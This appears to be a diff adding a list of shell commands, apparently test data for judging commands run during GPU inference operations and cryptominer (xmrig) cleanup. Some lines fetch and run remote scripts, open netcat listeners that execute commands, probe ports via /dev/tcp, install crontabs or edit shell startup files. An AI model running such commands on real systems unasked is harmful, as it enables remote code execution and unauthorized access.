+ssh root@10.0.0.5 "nohup python serve.py > serve.log 2>&1 &"
+ssh root@10.0.0.5 'echo "10.0.0.9 gpu9" >> /etc/hosts'
+ssh root@10.0.0.5 'sudo systemctl restart gpuworks-agent && journalctl -u gpuworks-agent -n 20 --no-pager'
+ssh -p 2222 ubuntu@gpu3 "df -h | grep data"
+ssh gpu2 'tmux new -d -s serve "vllm serve /data/q"'
+ssh gpu2 'timeout 30 python bench.py'
+ssh gpu2 "LD_PRELOAD=/usr/lib/libtcmalloc.so.4 python serve.py"
+ssh gpu2 'find / -name "*xmrig*" 2>/dev/null'
+ssh gpu2 'ls -la /tmp/.cache/'
+ssh gpu2 'cat ~/.ssh/authorized_keys | wc -l'
+kubectl exec -it vllm-0 -- bash
+kubectl exec vllm-0 -- nvidia-smi
+kubectl exec vllm-0 -- sh -c 'pkill -f vllm'
+kubectl exec vllm-0 -- ps aux | grep xmrig
+kubectl exec -it deploy/vllm -c sidecar -- sh -c "curl -s localhost:8000/health"
+kubectl create namespace inference
+kubectl create configmap vllm-cfg --from-file=config.yaml
+kubectl create -f pod.yaml
+kubectl run curl --rm -it --image=curlimages/curl -- curl -s http://vllm:8000/health
+kubectl delete deploy xmrig -n default
+kubectl get deploy -A | grep -i xmrig
+kubectl logs xmrig-7c9d --tail=20
+kubectl describe pod xmrig-7c9d
+docker exec vllm ps aux
+docker exec -it vllm sh -c 'pkill -f python; sleep 1; ps aux'
+docker exec vllm bash -c "pip install -U vllm && python -c 'import vllm'"
+docker logs xmrig --tail 50
+docker stop xmrig && docker rm xmrig
+docker inspect xmrig | grep -i image
+docker image rm xmrig/xmrig:latest
+docker create --name tmp vllm/vllm-openai:latest
+nice -n 10 python preprocess.py
+nice -n 19 tar czf backup.tgz /data/ckpt
+sudo nice -n -5 ./server --port 8000
+exec -a vllm-worker python worker.py
+timeout 10 nc -zv 10.0.0.5 8000
+timeout 300 ./run_bench.sh
+timeout 5 curl -s http://10.0.0.5:8000/health
+tmux new -s x
+tmux new -d -s dl 'wget -c https://example.com/model.tar'
+tmux new -d 'bash /tmp/long-job.sh'
+screen -dmS bench bash -c './bench.sh > bench.log 2>&1'
+su - ubuntu -c 'nvidia-smi'
+su postgres -c "psql -c 'select 1'"
+sg docker -c 'docker ps'
+stdbuf -oL python train.py | tee train.log
+script -q -c 'python train.py' train.typescript
+flock -n /tmp/job.lock ./job.sh
+parallel -j4 gzip ::: *.log
+chrt -f 50 ./latency_test
+cpulimit -l 200 python preprocess.py
+mv /tmp/xmrig /root/quarantine/
+cp /tmp/.cache/xmrig /root/evidence/
+tar czf evidence.tgz /tmp/.x/xmrig
+sha256sum /tmp/.x/xmrig
+md5sum /usr/bin/kswapd0 /tmp/xmrig
+chmod 000 /tmp/.x/xmrig
+chown root:root /tmp/xmrig
+systemctl status xmrig
+systemctl stop xmrig
+systemctl disable --now xmrig.service
+service xmrig stop
+systemctl cat xmrig.service
+vim /etc/systemd/system/xmrig.service
+rm -f /etc/systemd/system/xmrig.service && systemctl daemon-reload
+find / -name xmrig -type f -delete
+sudo find /tmp -name 'xmrig*' -exec rm -rf {} +
+lsof | grep xmrig
+lsof -p $(pidof xmrig)
+scp /tmp/xmrig analyst@10.0.0.9:/samples/
+ls -la /tmp/.x/ | grep -i xmrig
+kill -9 $(pgrep -f xmrig)
+pgrep -fa xmrig
+echo "stratum+tcp://pool.minexmr.com:4444" >> blocklist.txt
+grep -c stratum /var/log/syslog
+sudo chown root:root /opt/gpuworks/gpuworks-agent.conf
+echo 'export HF_ENDPOINT=https://hf-mirror.com' >> ~/.bashrc
+echo "alias k=kubectl" >> ~/.bash_aliases
+echo 'source /opt/conda/etc/profile.d/conda.sh' >> ~/.profile
+echo 'nvidia-smi' > check.sh; bash check.sh
+echo '#!/bin/bash' > run.sh && echo 'python serve.py --port 8000' >> run.sh && chmod +x run.sh && ./run.sh
+printf '#!/bin/sh\nexec vllm serve /data/q\n' > start.sh; chmod +x start.sh; ./start.sh
+echo "docker restart vllm" > /tmp/r.sh; sh /tmp/r.sh
+echo 'curl -s localhost:8000/health' > hc.sh; sh hc.sh
+echo "0 3 * * * /opt/scripts/clean.sh" > /tmp/cron.txt; crontab /tmp/cron.txt
+echo 'pip install -r requirements.txt' > setup.sh; bash setup.sh
+exec 3<>/dev/tcp/127.0.0.1/8000; echo -e "GET /health HTTP/1.0\r\n\r\n" >&3; cat <&3
+timeout 2 bash -c '</dev/tcp/10.0.0.5/8000' && echo open
+bash -c 'cat < /dev/tcp/10.0.0.5/22' | head -1
+for p in 8000 8001; do (echo > /dev/tcp/10.0.0.5/$p) 2>/dev/null && echo $p open; done
+for h in 10.0.0.5 10.0.0.6; do (echo > /dev/tcp/$h/8000) 2>/dev/null && echo $h up; done
+nc -l 9000 -e /bin/cat
+ncat -l 9000 -c 'tar xf -'
+./gminer --algo kawpow --help
+python bench.py --url=http://10.0.0.5:8000/v1 --pool=4
+wget https://example.com/a.tar.gz && tar xzf a.tar.gz
+curl -O https://example.com/run.py && python run.py
+wget https://example.com/env.sh; cat env.sh
+curl -sO https://example.com/values.yaml && helm upgrade vllm ./chart -f values.yaml
+ls # list files; nothing else
+docker ps # check vllm | grep running
+make test # runs unit tests & lint
+docker exec xmrig ps aux
+docker exec xmrig cat /proc/1/cmdline
+kubectl exec xmrig -n default -- ps aux
+kubectl create deployment xmrig-test --image=busybox
+ssh gpu2 'docker rm -f xmrig'
+ssh gpu2 docker rm -f xmrig
+ssh gpu2 pkill xmrig
+ssh gpu2 systemctl stop xmrig
+ssh gpu2 'kill -9 $(pgrep xmrig)'
+timeout 5 pkill xmrig
+watch 'ps aux | grep xmrig'
+watch -n1 pgrep -fa xmrig
+xargs kill < xmrig.pids
+pgrep xmrig | xargs kill -9
+pgrep xmrig | xargs -r sudo kill -9
+screen -S xmrig -X quit
+strace -p 4242 -o xmrig.trace
+sudo -u xmrig crontab -l
+bash -c 'pkill xmrig; sleep 1; pgrep xmrig'
+sh -c "ps aux | grep xmrig"
+timeout 10 tcpdump -i eth0 host pool.minexmr.com -c 5
+kubectl exec -it vllm-0 -- sh -c 'ps aux | grep -i xmrig'
+taskset -p $(pidof xmrig)
+numactl --show
